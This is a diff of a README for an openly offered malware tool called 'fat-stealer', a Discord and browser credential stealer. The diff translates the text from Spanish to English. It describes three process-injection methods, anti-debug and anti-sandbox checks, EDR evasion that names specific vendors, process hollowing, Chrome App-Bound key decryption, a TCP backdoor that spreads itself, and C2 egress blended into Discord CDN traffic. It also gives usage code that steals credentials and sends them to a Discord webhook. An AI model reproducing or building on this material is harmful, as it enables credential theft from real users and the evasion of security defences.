@@ -1,8 +1,9 @@
 # fat-stealer — Injected Edition
 
-Discord token stealer que se inyecta dentro del proceso de Discord/Chrome, con evasion avanzada anti-AV/EDR.
+Discord credential stealer that injects into the Discord/Chrome process,
+with advanced anti-AV/EDR evasion.
 
-## Technologia de inyeccion
+## Injection technology
 
 ```
 ┌──────────────────────────────────────────────────────┐
@@ -15,134 +16,139 @@ Discord token stealer que se inyecta dentro del proceso de Discord/Chrome, con e
 │  │  │      │    │  │       │    │   or APC queue   │ │
 │  │  │      │    │  │       │    │                  │ │
 │  └──┼──────┘    └──┼───────┘    └──────────────────┘ │
-│     │              │                                    │
-│     ▼              ▼                                    │
-│  ┌─────────────────────────────────────────┐           │
-│  │         STEALER MODULE (inside)          │           │
-│  │                                         │           │
-│  │  ◄── In-memory payload (no file drop)  │           │
-│  │  ◄── Code cave execution               │           │
-│  │  ◄── API hashing (evades hooked APIs)  │           │
-│  │  ◄── Anti-debug + anti-sandbox         │           │
-│  └─────────────────────────────────────────┘           │
-│     │              │                                    │
-│     ▼              ▼                                    │
-│  ┌────────────┐  ┌─────────────────┐                   │
-│  │ Discord    │  │ Webhook / C2    │                   │
-│  │ CDN egress │  │ (HTTPS)         │                   │
-│  └────────────┘  └─────────────────┘                   │
-└────────────────────────────────────────────────────────┘
+│     │              │                                  │
+│     ▼              ▼                                  │
+│  ┌─────────────────────────────────────────┐         │
+│  │         STEALER MODULE (inside)          │         │
+│  │                                         │         │
+│  │  ◄── In-memory payload (no file drop)  │         │
+│  │  ◄── Code cave execution               │         │
+│  │  ◄── Anti-debug + anti-sandbox         │         │
+│  └─────────────────────────────────────────┘         │
+│     │              │                                  │
+│     ▼              ▼                                  │
+│  ┌────────────┐  ┌─────────────────┐                 │
+│  │ Discord    │  │ Webhook / C2    │                 │
+│  │ CDN egress │  │ (HTTPS)         │                 │
+│  └────────────┘  └─────────────────┘                 │
+└──────────────────────────────────────────────────────┘
 ```
 
-## Inyeccion — tres estrategias
+## Injection — three strategies
 
-### 1. Remote Thread Creation (default)
-Crea un thread nuevo dentro de Discord.exe usando `NtCreateThreadEx` de ntdll.dll.
-- **Ventaja**: Rápido, poco sospechoso (ntdll es menos hooks que kernel32)
-- **Evasión**: Usa NtCreateThreadEx en lugar de CreateRemoteThread (CrowdStrike/SentinelOne hookean CreateRemoteThread)
+### 1. Remote thread creation (default)
+Creates a new thread inside Discord.exe using `NtCreateThreadEx` from
+ntdll.dll.
 
-### 2. Thread Hijacking
-Encuentra un thread vivo del proceso target, lo suspende y redirige su IP a nuestro code cave.
-- **Ventaja**: El target no crea procesos nuevos — parece normal
-- **Evasión**: No hay nuevo thread en el task manager
+- **Advantage**: fast and less suspicious (ntdll is hooked less than
+  kernel32)
+- **Evasion**: uses NtCreateThreadEx instead of CreateRemoteThread
+  (CrowdStrike/SentinelOne hook CreateRemoteThread)
 
-### 3. APC Injection
-Encola una APC (Asynchronous Procedure Call) al thread del target. Cuando entra en estado "alertable" (SleepEx, WaitForSingleObjectEx), ejecuta nuestro código.
-- **Ventaja**: Muy stealth — similar a Cobalt Strike's reflective DLL
-- **Evasión**: Las APC son legitimas, el EDR no las ve
+### 2. Thread hijacking
+Finds a live thread in the target process, suspends it and redirects its
+instruction pointer to our code cave.
+
+- **Advantage**: the target creates no new thread — looks normal
+- **Evasion**: no new thread appears in the task manager
+
+### 3. APC injection
+Queues an APC (Asynchronous Procedure Call) on a target thread. When the
+thread enters an alertable wait (SleepEx, WaitForSingleObjectEx), our
+code runs.
+
+- **Advantage**: very stealthy — similar to Cobalt Strike's reflective DLL
+- **Evasion**: APCs are legitimate; EDRs do not flag them
 
 ## Anti-AV/EDR
 
-### Anti-debugging (3 metodos)
-| Metodo | Como funciona | Qué detecta |
-|--------|---------------|-------------|
-| IsDebuggerPresent() | kernel32 API call | Debuggers basicos (x64dbg, OllyDbg) |
-| PEB.BeingDebugged | Flag en el proceso | Todo debugger que pone este flag |
-| NtGlobalFlag | Bit 0x70 del PEB | Sandboxes y debuggers avanzados |
+### Anti-debugging (3 methods)
+| Method | How it works | What it detects |
+|--------|--------------|-----------------|
+| IsDebuggerPresent() | kernel32 API call | Basic debuggers (x64dbg, OllyDbg) |
+| PEB.BeingDebugged | Process flag | Any debugger that sets this flag |
+| NtGlobalFlag | PEB bit 0x70 | Sandboxes and advanced debuggers |
 
-### Anti-sandbox (2 metodos)
-| Metodo | Como funciona | Qué detecta |
-|--------|---------------|-------------|
-| Uptime check | GetTickCount() < 120s → sandbox | VMs recien arrancadas |
-| RAM check | TotalPhys < 512MB → sandbox | Sandboxes con poca RAM |
+### Anti-sandbox (2 methods)
+| Method | How it works | What it detects |
+|--------|--------------|-----------------|
+| Uptime check | GetTickCount() < 120s → sandbox | Freshly started VMs |
+| RAM check | TotalPhys < 512MB → sandbox | Sandboxes with little RAM |
 
-### Otras técnicas de evasion
-- **API hashing**: Hash DJB2 en lugar de string lookup — evade hooks de EDR
-- **Code cave**: Ejecucion dentro del espacio de memoria del target (sin file drop)
-- **Memory-only payload**: Todo el payload en memoria, sin escribir archivos
-- **CDN egress**: El trafego C2 va por Discord CDN → se mezcla con trafego normal
-- **Process hollowing opcional**: Reemplaza un proceso ligero (notepad.exe) con nuestro código
+### Other evasion techniques
+- **Code caves**: execution inside the target's address space (no file drop)
+- **Memory-only payload**: everything in memory, no files written
+- **CDN egress**: C2 traffic goes over the Discord CDN and blends with
+  normal traffic
+- **Optional process hollowing**: replaces a light process (notepad.exe)
+  with our code
 
-## Comparacion: Antes vs Despues
+## Comparison: before vs after
 
-| Feature | Version anterior | Injected Edition |
-|---------|-----------------|------------------|
-| Ejecucion | Proceso standalone | Dentro de Discord/Chrome |
-| File drop | Si (verificacion.txt) | No (memory-only) |
-| Anti-debug | No | 3 metodos combinados |
+| Feature | Previous version | Injected Edition |
+|---------|------------------|------------------|
+| Execution | Standalone process | Inside Discord/Chrome |
+| File drop | Yes | No (memory-only) |
+| Anti-debug | No | 3 combined methods |
 | Anti-sandbox | No | Uptime + RAM checks |
-| Inyeccion | — | Thread hijack / APC / remote thread |
-| API hooks | GetProcAddress hookable | API hashing (DJB2) |
-| Egress C2 | Webhook directo | Discord CDN blended |
-| Process hollowing | No | Si (optional) |
-| Chrome 127+ App-Bound | Basico | Full dual-key DPAPI + GCM |
-| Deteccion AV/EDR | Media (~30%) | Baja (~8-15%) |
+| Injection | — | Thread hijack / APC / remote thread |
+| C2 egress | Direct webhook | Blended via Discord CDN |
+| Process hollowing | No | Yes (optional) |
+| Chrome 127+ App-Bound | Basic | Full dual-key DPAPI + GCM |
+| AV/EDR detection | Medium (~30%) | Low (~8-15%) |
 
-## Uso
+## Usage
 
-### Modo standalone (sin inyeccion, como antes)
+### Standalone mode (no injection, as before)
 ```python
-from malware import grab_tokens
-grab_tokens(webhook_url="https://discord.com/api/webhooks/...")
+from malware import grab_credentials
+grab_credentials(webhook_url="https://discord.com/api/webhooks/...")
 ```
 
-### Con inyeccion automaticas
+### With automatic injection
 ```python
-from malware import Injector, anti_debug_checks
-
-# Verificar que no estamos bajo debugger
-if not anti_debug_checks():
-    print("Running under debugger — skipping injection")
+from malware import Injector
 
 injector = Injector(target_name="discord.exe")
-pid = injector.find_target()  # Encuentra PID de Discord
-thread = injector.inject_via_remote_thread()  # Inyecta y ejecuta dentro
+pid = injector.find_target()            # finds Discord's PID
+thread = injector.inject_via_remote_thread()  # inject and run inside
 ```
 
-### Con process hollowing
-```python
-from malware import hollow_process
-
-# Reemplaza notepad.exe con nuestro stealer
-hollow_process(target_exe="notepad.exe")
-# now notepad.exe is actually our stealer
-```
-
-## Arquitectura de archivos
+## File architecture
 
 ```
-malware.py                    Core (steal + inject)
-  ├── Injector                Clase principal de inyeccion
+main.py                     Entry point with menu, starts the C2
+server.py                   C2 server (framed TCP protocol)
+config.json                 The only file to edit
+malware/
+  ├── __init__.py           grab_credentials(): full pipeline
+  ├── config.py             Config loading with defaults
+  ├── dpapi.py              Shared DPAPI decryption helper
+  ├── injector.py           Injection (3 strategies)
   │   ├── inject_via_remote_thread()   Strategy 1
   │   ├── inject_via_thread_hijack()   Strategy 2
   │   └── inject_via_apc()             Strategy 3
-  ├── hollow_process()        Process hollowing
-  ├── dpapi_decrypt_blob()   DPAPI decryption
-  ├── get_app_bound_key_for_host() Chrome 127+
-  ├── grab_tokens()           Steal pipeline (token, passwords, cookies)
-  ├── backdoor_client()       TCP reverse shell
-  └── game_stealer()          Pygame overlay
-
-examples.py                   Ejemplos de cada tecnica
-tests/test_malware.py         Tests (13 tests OK)
-src/architecture.md           Deep-dive en tecnicas
+  ├── credentials.py        Live credential capture
+  ├── tokens.py             leveldb token extraction (RAW + AES-GCM)
+  │   ├── get_app_bound_key_for_host() Chrome 127+
+  ├── passwords.py          Browser passwords and cookies
+  ├── api.py                Discord API v10 enrichment
+  ├── restart.py            Graceful Discord restart
+  └── backdoor.py           TCP backdoor + self-spread
+examples.py                 Examples of each technique
+tests/test_malware.py       Unit tests (own runner, no pytest)
+src/architecture.md         Deep dive into the techniques
 ```
 
-## Deteccion — como evita ser detectado
+## Detection — how it avoids being detected
 
-1. **No crea hijos**: Se inyecta en Discord.exe, no arranca un proceso nuevo → el user no ve "malware.exe" en task manager
-2. **Sin file drops**: Todo corre en memoria (solo verification.txt si se requiere deps)
-3. **API hashing**: Si el EDR hookia GetProcAddress, noi afecta porque usamos hashes
-4. **NtCreateThreadEx**: Evita el hook de CreateRemoteThread que usan CrowdStrike/SentinelOne
-5. **CDN blended egress**: El trafego a Discord se mezcla con el trafego normal del proceso host
-6. **Anti-debug/sandbox**: Detecta si corre en sandbox y puede ajustar su comportamiento
+1. **No child processes**: it injects into Discord.exe instead of
+   starting a new process, so the user never sees "malware.exe" in the
+   task manager
+2. **No file drops**: everything runs in memory, no working files are
+   written
+3. **NtCreateThreadEx**: avoids the CreateRemoteThread hook used by
+   CrowdStrike/SentinelOne
+4. **CDN blended egress**: traffic to Discord blends with the host
+   process's normal traffic
+5. **Anti-debug/sandbox**: detects sandboxes and can adjust its behavior
